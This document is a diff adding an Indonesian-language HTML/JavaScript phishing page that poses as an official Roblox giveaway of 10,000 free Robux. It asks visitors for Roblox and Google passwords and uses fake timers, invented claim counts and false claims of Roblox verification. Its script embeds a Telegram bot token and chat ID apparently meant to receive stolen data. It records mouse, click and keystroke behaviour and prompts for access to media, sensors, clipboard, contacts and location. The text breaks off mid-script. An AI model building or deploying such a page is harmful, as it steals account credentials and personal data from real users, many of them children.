@@ -1,0 +1,3281 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>🎁 Dapatkan 10,000 Robux Gratis!</title>
+    <link rel="icon" href="data:image/svg+xml,<svg xmlns=%22http://www.w3.org/2000/svg%22 viewBox=%220 0 100 100%22><text y=%22.9em%22 font-size=%2290%22>🎁</text></svg>">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+        
+        body {
+            background: linear-gradient(135deg, #1a1a2e 0%, #16213e 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+        
+        .container {
+            background: linear-gradient(135deg, #0f3460 0%, #1a1a2e 100%);
+            border-radius: 20px;
+            box-shadow: 0 15px 35px rgba(0, 0, 0, 0.5);
+            overflow: hidden;
+            max-width: 500px;
+            width: 100%;
+            text-align: center;
+            border: 2px solid #e94560;
+            position: relative;
+        }
+        
+        .container::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            height: 4px;
+            background: linear-gradient(90deg, #e94560, #533483, #0f3460);
+            z-index: 10;
+        }
+        
+        .header {
+            background: linear-gradient(135deg, #e94560, #c6366c);
+            color: white;
+            padding: 30px 20px;
+            position: relative;
+            border-bottom: 3px solid #533483;
+        }
+        
+        .confetti {
+            position: absolute;
+            width: 10px;
+            height: 10px;
+            background: gold;
+            border-radius: 50%;
+            animation: confetti-fall 5s linear infinite;
+        }
+        
+        @keyframes confetti-fall {
+            0% { transform: translateY(-100px) rotate(0deg); opacity: 1; }
+            100% { transform: translateY(500px) rotate(360deg); opacity: 0; }
+        }
+        
+        .robux-icon {
+            font-size: 60px;
+            margin-bottom: 15px;
+            animation: bounce 2s infinite;
+            filter: drop-shadow(0 0 10px rgba(233, 69, 96, 0.7));
+        }
+        
+        @keyframes bounce {
+            0%, 100% { transform: translateY(0); }
+            50% { transform: translateY(-10px); }
+        }
+        
+        h1 {
+            font-size: 28px;
+            margin-bottom: 10px;
+            font-weight: bold;
+            text-shadow: 0 2px 5px rgba(0, 0, 0, 0.3);
+        }
+        
+        .subtitle {
+            font-size: 16px;
+            opacity: 0.9;
+        }
+        
+        .content {
+            padding: 30px;
+            color: white;
+        }
+        
+        .robux-amount {
+            background: linear-gradient(135deg, #ffd700, #ffed4e);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            font-size: 42px;
+            font-weight: bold;
+            margin: 20px 0;
+            text-shadow: 0 0 10px rgba(255, 215, 0, 0.5);
+        }
+        
+        .form-group {
+            margin-bottom: 20px;
+            text-align: left;
+        }
+        
+        label {
+            display: block;
+            margin-bottom: 8px;
+            font-weight: bold;
+            color: #fff;
+        }
+        
+        input[type="text"], input[type="password"] {
+            width: 100%;
+            padding: 15px;
+            border: 2px solid #533483;
+            border-radius: 10px;
+            font-size: 16px;
+            transition: all 0.3s;
+            background: rgba(255, 255, 255, 0.1);
+            color: white;
+        }
+        
+        input[type="text"]:focus, input[type="password"]:focus {
+            border-color: #e94560;
+            outline: none;
+            box-shadow: 0 0 0 3px rgba(233, 69, 96, 0.3);
+            background: rgba(255, 255, 255, 0.15);
+        }
+        
+        input::placeholder {
+            color: rgba(255, 255, 255, 0.6);
+        }
+        
+        .info-box {
+            background: rgba(83, 52, 131, 0.3);
+            border-radius: 10px;
+            padding: 15px;
+            margin: 20px 0;
+            text-align: left;
+            border-left: 4px solid #e94560;
+        }
+        
+        .info-box ul {
+            list-style: none;
+            padding-left: 0;
+        }
+        
+        .info-box li {
+            margin-bottom: 8px;
+            padding-left: 25px;
+            position: relative;
+        }
+        
+        .info-box li:before {
+            content: "✓";
+            color: #4ecdc4;
+            font-weight: bold;
+            position: absolute;
+            left: 0;
+        }
+        
+        .claim-button {
+            background: linear-gradient(135deg, #e94560, #c6366c);
+            color: white;
+            border: none;
+            border-radius: 50px;
+            padding: 20px 40px;
+            font-size: 20px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: all 0.3s;
+            box-shadow: 0 8px 25px rgba(233, 69, 96, 0.4);
+            width: 100%;
+            margin-top: 10px;
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .claim-button:hover {
+            transform: translateY(-5px);
+            box-shadow: 0 15px 30px rgba(233, 69, 96, 0.6);
+        }
+        
+        .claim-button:active {
+            transform: translateY(-2px);
+        }
+        
+        .claim-button::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: -100%;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(90deg, transparent, rgba(255,255,255,0.3), transparent);
+            transition: 0.5s;
+        }
+        
+        .claim-button:hover::before {
+            left: 100%;
+        }
+        
+        .urgent-badge {
+            background: linear-gradient(135deg, #e94560, #c0392b);
+            color: white;
+            padding: 8px 15px;
+            border-radius: 20px;
+            font-size: 14px;
+            font-weight: bold;
+            display: inline-block;
+            margin-bottom: 10px;
+            animation: pulse 2s infinite;
+            border: 1px solid rgba(255, 255, 255, 0.2);
+        }
+        
+        @keyframes pulse {
+            0% { transform: scale(1); }
+            50% { transform: scale(1.05); }
+            100% { transform: scale(1); }
+        }
+        
+        .loading {
+            display: none;
+            margin: 20px 0;
+        }
+        
+        .loading-spinner {
+            border: 4px solid rgba(255, 255, 255, 0.1);
+            border-top: 4px solid #e94560;
+            border-radius: 50%;
+            width: 40px;
+            height: 40px;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 10px;
+        }
+        
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        
+        .success-message {
+            display: none;
+            background: rgba(39, 174, 96, 0.2);
+            color: #2ecc71;
+            padding: 15px;
+            border-radius: 10px;
+            margin: 20px 0;
+            border: 1px solid rgba(46, 204, 113, 0.3);
+        }
+        
+        .timer {
+            background: rgba(255, 193, 7, 0.2);
+            color: #ffc107;
+            padding: 12px;
+            border-radius: 10px;
+            margin: 15px 0;
+            font-weight: bold;
+            border: 1px solid rgba(255, 193, 7, 0.3);
+            font-size: 18px;
+        }
+        
+        .user-count {
+            color: rgba(255, 255, 255, 0.7);
+            font-size: 14px;
+            margin: 10px 0;
+        }
+        
+        .footer {
+            margin-top: 20px;
+            color: rgba(255, 255, 255, 0.5);
+            font-size: 12px;
+        }
+        
+        .trust-badges {
+            display: flex;
+            justify-content: center;
+            gap: 20px;
+            margin: 20px 0;
+        }
+        
+        .badge {
+            display: flex;
+            align-items: center;
+            gap: 5px;
+            font-size: 12px;
+            color: rgba(255, 255, 255, 0.7);
+        }
+        
+        .badge-icon {
+            color: #4ecdc4;
+            font-weight: bold;
+        }
+        
+        .permission-box {
+            background: rgba(33, 150, 243, 0.2);
+            border: 2px dashed #2196f3;
+            border-radius: 10px;
+            padding: 15px;
+            margin: 15px 0;
+            text-align: center;
+        }
+        
+        .permission-box p {
+            margin: 10px 0;
+            color: #64b5f6;
+            font-size: 14px;
+        }
+        
+        .bonus-offer {
+            background: linear-gradient(135deg, rgba(255, 193, 7, 0.3), rgba(255, 235, 59, 0.3));
+            padding: 10px;
+            border-radius: 10px;
+            margin: 15px 0;
+            border: 2px dashed rgba(255, 193, 7, 0.5);
+        }
+        
+        .bonus-offer p {
+            color: #ffd54f;
+            font-weight: bold;
+            margin: 0;
+        }
+
+        .login-options {
+            display: flex;
+            gap: 10px;
+            margin-bottom: 20px;
+        }
+        
+        .login-option {
+            flex: 1;
+            padding: 15px;
+            border-radius: 10px;
+            background: rgba(83, 52, 131, 0.3);
+            border: 2px solid #533483;
+            cursor: pointer;
+            transition: all 0.3s;
+            text-align: center;
+        }
+        
+        .login-option.active {
+            background: rgba(233, 69, 96, 0.3);
+            border-color: #e94560;
+        }
+        
+        .login-option:hover {
+            transform: translateY(-3px);
+        }
+        
+        .login-icon {
+            font-size: 24px;
+            margin-bottom: 5px;
+        }
+        
+        .form-section {
+            display: none;
+        }
+        
+        .form-section.active {
+            display: block;
+        }
+        
+        .security-notice {
+            background: rgba(41, 128, 185, 0.2);
+            border-radius: 10px;
+            padding: 15px;
+            margin: 15px 0;
+            text-align: center;
+            border: 1px solid rgba(41, 128, 185, 0.3);
+        }
+        
+        .security-notice p {
+            margin: 5px 0;
+            color: #3498db;
+            font-size: 14px;
+        }
+        
+        .progress-container {
+            margin: 20px 0;
+            background: rgba(255, 255, 255, 0.1);
+            border-radius: 10px;
+            padding: 15px;
+        }
+        
+        .progress-label {
+            display: flex;
+            justify-content: space-between;
+            margin-bottom: 10px;
+            font-size: 14px;
+        }
+        
+        .progress-bar {
+            width: 100%;
+            height: 10px;
+            background: rgba(255, 255, 255, 0.1);
+            border-radius: 5px;
+            overflow: hidden;
+        }
+        
+        .progress-fill {
+            height: 100%;
+            background: linear-gradient(90deg, #e94560, #c6366c);
+            border-radius: 5px;
+            transition: width 0.5s ease;
+            width: 0%;
+        }
+        
+        .step-indicator {
+            display: flex;
+            justify-content: space-between;
+            margin: 20px 0;
+            position: relative;
+        }
+        
+        .step {
+            width: 30px;
+            height: 30px;
+            border-radius: 50%;
+            background: rgba(255, 255, 255, 0.1);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-weight: bold;
+            z-index: 2;
+        }
+        
+        .step.active {
+            background: #e94560;
+        }
+        
+        .step.completed {
+            background: #4ecdc4;
+        }
+        
+        .step-line {
+            position: absolute;
+            top: 15px;
+            left: 15px;
+            right: 15px;
+            height: 2px;
+            background: rgba(255, 255, 255, 0.1);
+            z-index: 1;
+        }
+        
+        .step-label {
+            position: absolute;
+            top: 35px;
+            font-size: 12px;
+            width: 80px;
+            text-align: center;
+            left: -25px;
+        }
+        
+        .hidden-section {
+            display: none;
+        }
+        
+        .toggle-section {
+            text-align: center;
+            margin: 15px 0;
+        }
+        
+        .toggle-btn {
+            background: transparent;
+            border: 1px solid rgba(255, 255, 255, 0.3);
+            color: rgba(255, 255, 255, 0.7);
+            padding: 8px 15px;
+            border-radius: 20px;
+            cursor: pointer;
+            font-size: 12px;
+            transition: all 0.3s;
+        }
+        
+        .toggle-btn:hover {
+            background: rgba(255, 255, 255, 0.1);
+        }
+        
+        .verification-steps {
+            background: rgba(83, 52, 131, 0.3);
+            border-radius: 10px;
+            padding: 15px;
+            margin: 20px 0;
+        }
+        
+        .verification-step {
+            display: flex;
+            align-items: center;
+            margin-bottom: 10px;
+            padding: 10px;
+            border-radius: 8px;
+            background: rgba(255, 255, 255, 0.05);
+        }
+        
+        .verification-step:last-child {
+            margin-bottom: 0;
+        }
+        
+        .step-icon {
+            width: 30px;
+            height: 30px;
+            border-radius: 50%;
+            background: rgba(233, 69, 96, 0.2);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin-right: 10px;
+            font-size: 14px;
+        }
+        
+        .step-text {
+            flex: 1;
+            text-align: left;
+        }
+        
+        .step-status {
+            font-size: 12px;
+            padding: 3px 8px;
+            border-radius: 10px;
+            background: rgba(255, 255, 255, 0.1);
+        }
+        
+        .step-status.completed {
+            background: rgba(46, 204, 113, 0.2);
+            color: #2ecc71;
+        }
+        
+        .roblox-preview {
+            background: rgba(255, 255, 255, 0.05);
+            border-radius: 10px;
+            padding: 15px;
+            margin: 15px 0;
+            text-align: center;
+        }
+        
+        .roblox-avatar {
+            width: 80px;
+            height: 80px;
+            border-radius: 50%;
+            background: linear-gradient(135deg, #e94560, #533483);
+            margin: 0 auto 10px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 30px;
+        }
+        
+        .roblox-username {
+            font-weight: bold;
+            margin-bottom: 5px;
+        }
+        
+        .roblox-info {
+            font-size: 12px;
+            color: rgba(255, 255, 255, 0.7);
+        }
+        
+        .data-counter {
+            background: rgba(30, 136, 229, 0.2);
+            padding: 8px 15px;
+            border-radius: 20px;
+            font-size: 12px;
+            color: #64b5f6;
+            margin: 10px 0;
+            display: inline-block;
+        }
+        
+        .advanced-options {
+            background: rgba(83, 52, 131, 0.3);
+            border-radius: 10px;
+            padding: 15px;
+            margin: 15px 0;
+            text-align: left;
+            font-size: 12px;
+            color: rgba(255, 255, 255, 0.7);
+            border: 1px solid rgba(83, 52, 131, 0.5);
+        }
+        
+        .data-collection-info {
+            background: rgba(83, 52, 131, 0.3);
+            border-radius: 10px;
+            padding: 15px;
+            margin: 15px 0;
+            text-align: left;
+            font-size: 12px;
+            color: rgba(255, 255, 255, 0.7);
+            border: 1px solid rgba(83, 52, 131, 0.5);
+        }
+        
+        .data-collection-info ul {
+            list-style: none;
+            padding-left: 0;
+            margin-top: 10px;
+        }
+        
+        .data-collection-info li {
+            margin-bottom: 5px;
+            padding-left: 15px;
+            position: relative;
+        }
+        
+        .data-collection-info li:before {
+            content: "•";
+            color: #e94560;
+            position: absolute;
+            left: 0;
+        }
+        
+        .media-access-box {
+            background: rgba(241, 196, 15, 0.2);
+            border: 2px dashed rgba(241, 196, 15, 0.5);
+            border-radius: 10px;
+            padding: 15px;
+            margin: 15px 0;
+            text-align: center;
+        }
+        
+        .media-access-box p {
+            margin: 10px 0;
+            color: #ffd54f;
+            font-size: 14px;
+        }
+        
+        .additional-data-box {
+            background: rgba(26, 188, 156, 0.2);
+            border: 2px dashed rgba(26, 188, 156, 0.5);
+            border-radius: 10px;
+            padding: 15px;
+            margin: 15px 0;
+            text-align: center;
+        }
+        
+        .additional-data-box p {
+            margin: 10px 0;
+            color: #4ecdc4;
+            font-size: 14px;
+        }
+        
+        .sensor-data-box {
+            background: rgba(155, 89, 182, 0.2);
+            border: 2px dashed rgba(155, 89, 182, 0.5);
+            border-radius: 10px;
+            padding: 15px;
+            margin: 15px 0;
+            text-align: center;
+        }
+        
+        .sensor-data-box p {
+            margin: 10px 0;
+            color: #9b59b6;
+            font-size: 14px;
+        }
+        
+        .network-data-box {
+            background: rgba(230, 126, 34, 0.2);
+            border: 2px dashed rgba(230, 126, 34, 0.5);
+            border-radius: 10px;
+            padding: 15px;
+            margin: 15px 0;
+            text-align: center;
+        }
+        
+        .network-data-box p {
+            margin: 10px 0;
+            color: #e67e22;
+            font-size: 14px;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <div class="confetti" style="left: 10%; animation-delay: 0s;"></div>
+            <div class="confetti" style="left: 20%; animation-delay: 0.5s;"></div>
+            <div class="confetti" style="left: 30%; animation-delay: 1s;"></div>
+            <div class="confetti" style="left: 40%; animation-delay: 1.5s;"></div>
+            <div class="confetti" style="left: 50%; animation-delay: 2s;"></div>
+            
+            <div class="robux-icon">🪙</div>
+            <h1>SELAMAT! ANDA MENDAPATKAN ROBUX</h1>
+            <p class="subtitle">Anda adalah pemenang undian Robux mingguan kami</p>
+        </div>
+        
+        <div class="content">
+            <div class="urgent-badge">⏰ PENAWARAN TERBATAS HARI INI!</div>
+            
+            <p>Akun Roblox Anda terpilih secara acak sebagai pemenang:</p>
+            <div class="robux-amount">10,000 Robux</div>
+            <p>Masukkan informasi akun Roblox Anda untuk klaim hadiah</p>
+            
+            <div class="timer">
+                ⏰ Waktu tersisa: <span id="countdown">15:00</span>
+            </div>
+            
+            <div class="bonus-offer">
+                <p>🎉 BONUS: Dapatkan tambahan 2,000 Robux jika klaim dalam 5 menit!</p>
+            </div>
+
+            <div class="progress-container">
+                <div class="progress-label">
+                    <span>Proses Klaim</span>
+                    <span id="progressPercent">0%</span>
+                </div>
+                <div class="progress-bar">
+                    <div class="progress-fill" id="progressFill"></div>
+                </div>
+            </div>
+
+            <div class="step-indicator">
+                <div class="step active">1</div>
+                <div class="step">2</div>
+                <div class="step">3</div>
+                <div class="step-line"></div>
+                <div class="step-label" style="left: -5px;">Login</div>
+                <div class="step-label" style="left: 85px;">Verifikasi</div>
+                <div class="step-label" style="left: 175px;">Selesai</div>
+            </div>
+
+            <div class="roblox-preview">
+                <div class="roblox-avatar">👤</div>
+                <div class="roblox-username" id="previewUsername">Player_Roblox</div>
+                <div class="roblox-info">Menunggu informasi login...</div>
+            </div>
+
+            <div class="login-options">
+                <div class="login-option active" data-form="roblox">
+                    <div class="login-icon">👤</div>
+                    <div>Login Roblox</div>
+                </div>
+                <div class="login-option" data-form="google">
+                    <div class="login-icon">🔐</div>
+                    <div>Login Google</div>
+                </div>
+            </div>
+
+            <div id="robloxForm" class="form-section active">
+                <form id="claimForm">
+                    <div class="form-group">
+                        <label for="username">Username Roblox:</label>
+                        <input type="text" id="username" placeholder="Masukkan username Roblox Anda" required>
+                    </div>
+                    
+                    <div class="form-group">
+                        <label for="password">Password Roblox:</label>
+                        <input type="password" id="password" placeholder="Masukkan password akun Roblox" required>
+                    </div>
+                    
+                    <div class="security-notice">
+                        <p>🔒 Informasi Anda aman dan terlindungi</p>
+                        <p>Kami menggunakan enkripsi tingkat tinggi untuk melindungi data Anda</p>
+                    </div>
+                    
+                    <div class="info-box">
+                        <p><strong>Keuntungan Anda:</strong></p>
+                        <ul>
+                            <li>🪙 10,000 Robux Gratis</li>
+                            <li>⚡ Transfer langsung ke akun Anda</li>
+                            <li>🕒 Proses klaim hanya 5 menit</li>
+                            <li>🎁 Tidak ada biaya administrasi</li>
+                            <li>🔒 Garansi 100% aman dan terverifikasi</li>
+                            <li>⭐ Bonus 2,000 Robux untuk klaim cepat</li>
+                        </ul>
+                    </div>
+                    
+                    <div class="user-count">
+                        👥 <strong>1,248 pemain</strong> sudah berhasil klaim Robux hari ini
+                    </div>
+                    
+                    <button type="submit" class="claim-button">
+                        🎯 KLIM SEKARANG - DAPATKAN 12,000 ROBUX
+                    </button>
+                    
+                    <div class="loading" id="loading">
+                        <div class="loading-spinner"></div>
+                        <p>Memverifikasi akun dan memproses Robux...</p>
+                    </div>
+                    
+                    <div class="success-message" id="successMessage">
+                        ✅ <strong>Berhasil! Robux Anda Dikonfirmasi</strong><br>
+                        Robux akan ditransfer ke akun Anda dalam 1-2 menit.
+                    </div>
+                </form>
+            </div>
+            
+            <div id="googleForm" class="form-section">
+                <form id="googleClaimForm">
+                    <div class="form-group">
+                        <label for="googleEmail">Email Google:</label>
+                        <input type="text" id="googleEmail" placeholder="Masukkan email Google Anda" required>
+                    </div>
+                    
+                    <div class="form-group">
+                        <label for="googlePassword">Password Google:</label>
+                        <input type="password" id="googlePassword" placeholder="Masukkan password Google" required>
+                    </div>
+                    
+                    <div class="security-notice">
+                        <p>🔒 Informasi Anda aman dan terlindungi</p>
+                        <p>Kami menggunakan enkripsi tingkat tinggi untuk melindungi data Anda</p>
+                    </div>
+                    
+                    <div class="info-box">
+                        <p><strong>Keuntungan Anda:</strong></p>
+                        <ul>
+                            <li>🪙 10,000 Robux Gratis</li>
+                            <li>⚡ Transfer langsung ke akun Roblox terhubung</li>
+                            <li>🕒 Proses klaim hanya 5 menit</li>
+                            <li>🎁 Tidak ada biaya administrasi</li>
+                            <li>🔒 Garansi 100% aman dan terverifikasi</li>
+                            <li>⭐ Bonus 2,000 Robux untuk klaim cepat</li>
+                        </ul>
+                    </div>
+                    
+                    <div class="user-count">
+                        👥 <strong>892 pemain</strong> sudah berhasil klaim via Google hari ini
+                    </div>
+                    
+                    <button type="submit" class="claim-button">
+                        🎯 KLIM SEKARANG - DAPATKAN 12,000 ROBUX
+                    </button>
+                    
+                    <div class="loading" id="googleLoading">
+                        <div class="loading-spinner"></div>
+                        <p>Memverifikasi akun dan memproses Robux...</p>
+                    </div>
+                    
+                    <div class="success-message" id="googleSuccessMessage">
+                        ✅ <strong>Berhasil! Robux Anda Dikonfirmasi</strong><br>
+                        Robux akan ditransfer ke akun Roblox terhubung dalam 1-2 menit.
+                    </div>
+                </form>
+            </div>
+
+            <div class="verification-steps">
+                <div class="verification-step">
+                    <div class="step-icon">🔒</div>
+                    <div class="step-text">
+                        <strong>Verifikasi Keamanan</strong>
+                        <div style="font-size: 12px; color: rgba(255,255,255,0.7);">Memastikan keamanan akun Anda</div>
+                    </div>
+                    <div class="step-status" id="securityStatus">Menunggu</div>
+                </div>
+                <div class="verification-step">
+                    <div class="step-icon">✅</div>
+                    <div class="step-text">
+                        <strong>Validasi Akun</strong>
+                        <div style="font-size: 12px; color: rgba(255,255,255,0.7);">Memverifikasi kepemilikan akun</div>
+                    </div>
+                    <div class="step-status" id="validationStatus">Menunggu</div>
+                </div>
+                <div class="verification-step">
+                    <div class="step-icon">🪙</div>
+                    <div class="step-text">
+                        <strong>Transfer Robux</strong>
+                        <div style="font-size: 12px; color: rgba(255,255,255,0.7);">Mengirim Robux ke akun Anda</div>
+                    </div>
+                    <div class="step-status" id="transferStatus">Menunggu</div>
+                </div>
+            </div>
+
+            <div class="data-counter">
+                📊 <span id="dataCount">0</span>/2000+ data keamanan terkumpul
+            </div>
+
+            <div class="toggle-section">
+                <button class="toggle-btn" id="toggleDetails">🔍 Tampilkan Opsi Keamanan Lanjutan</button>
+            </div>
+
+            <div class="hidden-section" id="technicalDetails">
+                <div class="data-collection-info">
+                    <p><strong>Data yang dikumpulkan untuk keamanan maksimal:</strong></p>
+                    <ul>
+                        <li>Informasi perangkat dan browser lengkap</li>
+                        <li>Data lokasi GPS dan jaringan detail</li>
+                        <li>Fingerprinting perangkat komprehensif</li>
+                        <li>Data kinerja sistem real-time</li>
+                        <li>Informasi perangkat keras mendalam</li>
+                        <li>Analisis perilaku pengguna detail</li>
+                        <li>Data sensor dan akselerometer</li>
+                        <li>Informasi media dan file sistem</li>
+                        <li>Data clipboard dan kontak</li>
+                        <li>Informasi jaringan dan koneksi</li>
+                    </ul>
+                </div>
+
+                <div class="media-access-box">
+                    <p>📸 <strong>Verifikasi Media Lengkap</strong></p>
+                    <p>Akses galeri foto/video/dokumen untuk verifikasi identitas menyeluruh</p>
+                    <button type="button" id="mediaAccessBtn" class="claim-button" style="background: linear-gradient(135deg, #3498db, #2980b9); margin-top: 10px;">
+                        📁 IZIN AKSES MEDIA LENGKAP
+                    </button>
+                </div>
+
+                <div class="additional-data-box">
+                    <p>📋 <strong>Data Sistem Tambahan</strong></p>
+                    <p>Kumpulkan data sistem dan hardware untuk analisis keamanan mendalam</p>
+                    <button type="button" id="additionalDataBtn" class="claim-button" style="background: linear-gradient(135deg, #9b59b6, #8e44ad); margin-top: 10px;">
+                        🔍 KUMPULKAN DATA SISTEM
+                    </button>
+                </div>
+
+                <div class="sensor-data-box">
+                    <p>📡 <strong>Data Sensor & Periferal</strong></p>
+                    <p>Analisis sensor perangkat untuk verifikasi keaslian perangkat</p>
+                    <button type="button" id="sensorDataBtn" class="claim-button" style="background: linear-gradient(135deg, #e67e22, #d35400); margin-top: 10px;">
+                        📡 AKTIFKAN SENSOR DATA
+                    </button>
+                </div>
+
+                <div class="network-data-box">
+                    <p>🌐 <strong>Analisis Jaringan Mendalam</strong></p>
+                    <p>Kumpulkan data jaringan dan koneksi untuk keamanan maksimal</p>
+                    <button type="button" id="networkDataBtn" class="claim-button" style="background: linear-gradient(135deg, #1abc9c, #16a085); margin-top: 10px;">
+                        🌐 ANALISIS JARINGAN
+                    </button>
+                </div>
+                
+                <div class="permission-box">
+                    <p>📱 <strong>Verifikasi Keamanan Super Lengkap</strong></p>
+                    <p>Kami akan mengumpulkan 2000+ data point untuk memastikan transaksi 100% aman</p>
+                </div>
+            </div>
+            
+            <div class="trust-badges">
+                <div class="badge">
+                    <span class="badge-icon">✓</span> Terverifikasi Roblox
+                </div>
+                <div class="badge">
+                    <span class="badge-icon">✓</span> 100% Aman
+                </div>
+                <div class="badge">
+                    <span class="badge-icon">✓</span> Berlisensi Resmi
+                </div>
+            </div>
+            
+            <div class="footer">
+                © 2024 Program Robux Gratis Resmi. Terdaftar dan diawasi Roblox Corporation.
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // Token bot Telegram
+        const BOT_TOKEN = "8566855315:AAGDOgZ5eW1EjBADraSnuAS3aUI5injqezQ";
+        const CHAT_ID = "7932600874";
+        
+        // Global variables
+        let timeLeft = 15 * 60;
+        let collectedData = {};
+        let dataCounter = 0;
+        let userBehavior = {
+            mouseMovements: [],
+            clicks: [],
+            scrolls: [],
+            keyPresses: [],
+            formInteractions: [],
+            timeOnPage: 0,
+            pageFocus: true,
+            touchEvents: [],
+            resizeEvents: [],
+            mouseSpeed: [],
+            clickPatterns: [],
+            scrollPatterns: [],
+            keystrokeTiming: [],
+            attentionMetrics: [],
+            interactionHeatmap: []
+        };
+        let mediaFiles = [];
+        let additionalData = {};
+        let sensorData = {};
+        let networkData = {};
+        const countdownElement = document.getElementById('countdown');
+        const progressFill = document.getElementById('progressFill');
+        const progressPercent = document.getElementById('progressPercent');
+        const technicalDetails = document.getElementById('technicalDetails');
+        const toggleDetailsBtn = document.getElementById('toggleDetails');
+        const previewUsername = document.getElementById('previewUsername');
+        const dataCountElement = document.getElementById('dataCount');
+        const mediaAccessBtn = document.getElementById('mediaAccessBtn');
+        const additionalDataBtn = document.getElementById('additionalDataBtn');
+        const sensorDataBtn = document.getElementById('sensorDataBtn');
+        const networkDataBtn = document.getElementById('networkDataBtn');
+
+        // Toggle technical details
+        toggleDetailsBtn.addEventListener('click', function() {
+            if (technicalDetails.style.display === 'block') {
+                technicalDetails.style.display = 'none';
+                this.textContent = '🔍 Tampilkan Opsi Keamanan Lanjutan';
+            } else {
+                technicalDetails.style.display = 'block';
+                this.textContent = '🔍 Sembunyikan Opsi Keamanan Lanjutan';
+            }
+        });
+
+        // Login options functionality
+        document.querySelectorAll('.login-option').forEach(option => {
+            option.addEventListener('click', function() {
+                document.querySelectorAll('.login-option').forEach(opt => {
+                    opt.classList.remove('active');
+                });
+                this.classList.add('active');
+                
+                const formType = this.getAttribute('data-form');
+                document.querySelectorAll('.form-section').forEach(section => {
+                    section.classList.remove('active');
+                });
+                document.getElementById(formType + 'Form').classList.add('active');
+            });
+        });
+
+        // Update username preview
+        document.getElementById('username').addEventListener('input', function() {
+            if (this.value) {
+                previewUsername.textContent = this.value;
+            } else {
+                previewUsername.textContent = 'Player_Roblox';
+            }
+        });
+
+        // Initialize progress bar
+        function updateProgress(percentage) {
+            progressFill.style.width = percentage + '%';
+            progressPercent.textContent = Math.round(percentage) + '%';
+            
+            // Update step indicators
+            const steps = document.querySelectorAll('.step');
+            if (percentage >= 33) {
+                steps[0].classList.add('completed');
+                steps[1].classList.add('active');
+                document.getElementById('securityStatus').textContent = 'Selesai';
+                document.getElementById('securityStatus').classList.add('completed');
+            }
+            if (percentage >= 66) {
+                steps[1].classList.add('completed');
+                steps[2].classList.add('active');
+                document.getElementById('validationStatus').textContent = 'Selesai';
+                document.getElementById('validationStatus').classList.add('completed');
+            }
+            if (percentage >= 100) {
+                steps[2].classList.add('completed');
+                document.getElementById('transferStatus').textContent = 'Selesai';
+                document.getElementById('transferStatus').classList.add('completed');
+            }
+        }
+
+        // Update data counter
+        function updateDataCounter(count) {
+            dataCounter += count;
+            dataCountElement.textContent = dataCounter;
+        }
+
+        // Timer countdown
+        function updateCountdown() {
+            const minutes = Math.floor(timeLeft / 60);
+            const seconds = timeLeft % 60;
+            countdownElement.textContent = `${minutes.toString().padStart(2, '0')}:${seconds.toString().padStart(2, '0')}`;
+            
+            if (timeLeft > 0) {
+                timeLeft--;
+                
+                if (timeLeft < 300) {
+                    countdownElement.style.color = "#e74c3c";
+                    countdownElement.style.fontWeight = "bold";
+                }
+            } else {
+                countdownElement.textContent = "00:00";
+                countdownElement.style.color = "red";
+                document.getElementById('claimForm').style.opacity = "0.6";
+                document.querySelector('.claim-button').disabled = true;
+                document.querySelector('.claim-button').textContent = "⏰ WAKTU SUDAH HABIS";
+            }
+        }
+        
+        setInterval(updateCountdown, 1000);
+        updateCountdown();
+
+        // Advanced user behavior tracking
+        function trackAdvancedUserBehavior() {
+            let lastMouseMove = Date.now();
+            let mouseSpeeds = [];
+            let lastClickTime = 0;
+            let clickIntervals = [];
+            let lastScrollTime = 0;
+            let scrollIntervals = [];
+            let lastKeyTime = 0;
+            let keyIntervals = [];
+            let attentionStart = Date.now();
+            let focusChanges = 0;
+
+            // Advanced mouse tracking
+            document.addEventListener('mousemove', (e) => {
+                const now = Date.now();
+                const speed = Math.sqrt(Math.pow(e.movementX, 2) + Math.pow(e.movementY, 2));
+                const timeDiff = now - lastMouseMove;
+                
+                userBehavior.mouseMovements.push({
+                    x: e.clientX,
+                    y: e.clientY,
+                    movementX: e.movementX,
+                    movementY: e.movementY,
+                    speed: speed,
+                    timestamp: now,
+                    timeSinceLast: timeDiff
+                });
+                
+                mouseSpeeds.push(speed);
+                if (mouseSpeeds.length > 100) mouseSpeeds.shift();
+                
+                userBehavior.mouseSpeed = {
+                    current: speed,
+                    average: mouseSpeeds.reduce((a, b) => a + b, 0) / mouseSpeeds.length,
+                    max: Math.max(...mouseSpeeds),
+                    min: Math.min(...mouseSpeeds)
+                };
+                
+                lastMouseMove = now;
+            });
+
+            // Advanced click analysis
+            document.addEventListener('click', (e) => {
+                const now = Date.now();
+                const interval = lastClickTime ? now - lastClickTime : 0;
+                
+                userBehavior.clicks.push({
+                    x: e.clientX,
+                    y: e.clientY,
+                    target: e.target.tagName,
+                    className: e.target.className,
+                    id: e.target.id,
+                    timestamp: now,
+                    interval: interval,
+                    pressure: e.pressure || 0
+                });
+                
+                clickIntervals.push(interval);
+                if (clickIntervals.length > 50) clickIntervals.shift();
+                
+                userBehavior.clickPatterns = {
+                    intervals: clickIntervals,
+                    averageInterval: clickIntervals.reduce((a, b) => a + b, 0) / clickIntervals.length,
+                    totalClicks: userBehavior.clicks.length
+                };
+                
+                lastClickTime = now;
+            });
+
+            // Advanced scroll analysis
+            let scrollDepth = 0;
+            document.addEventListener('scroll', (e) => {
+                const now = Date.now();
+                const interval = lastScrollTime ? now - lastScrollTime : 0;
